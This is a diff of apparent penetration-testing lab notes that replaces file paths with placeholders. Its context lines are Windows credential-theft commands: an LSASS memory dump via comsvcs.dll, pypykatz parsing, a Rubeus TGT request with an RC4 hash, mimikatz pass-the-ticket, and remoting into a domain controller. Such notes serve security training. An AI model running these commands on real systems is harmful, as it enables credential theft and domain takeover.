@@ -69,7 +69,7 @@ rundll32 C:\windows\system32\comsvcs.dll, MiniDump <PID> C:\lsass.dmp full
 
 ```bash
 # Parse dump file on Linux
-pypykatz lsa minidump /home/user/lsass.dmp
+pypykatz lsa minidump <WORKDIR>/lsass.dmp
 ```
 
 ```powershell
@@ -217,7 +217,7 @@ Rubeus.exe asktgt /domain:inlanefreight.htb /user:plaintext /rc4:3f74aa8f08f712f
 #### Inject ticket — Mimikatz
 
 ```powershell
-mimikatz.exe privilege::debug "kerberos::ptt C:\Users\user\[0;6c680]-2-0-40e10000-plaintext@krbtgt-inlanefreight.htb.kirbi"
+mimikatz.exe privilege::debug "kerberos::ptt C:\Users\<USER>\[0;6c680]-2-0-40e10000-plaintext@krbtgt-inlanefreight.htb.kirbi"
 
 # Open new cmd with imported ticket
 mimikatz # misc::cmd
@@ -233,7 +233,7 @@ klist    # lists currently cached tickets
 
 ```powershell
 # Import ticket, then PSRemote
-mimikatz.exe privilege::debug "kerberos::ptt C:\Users\Administrator\Desktop\john.kirbi" exit
+mimikatz.exe privilege::debug "kerberos::ptt C:\Users\<USER>\Desktop\john.kirbi" exit
 powershell.exe
 Enter-PSSession -ComputerName DC01
 ```
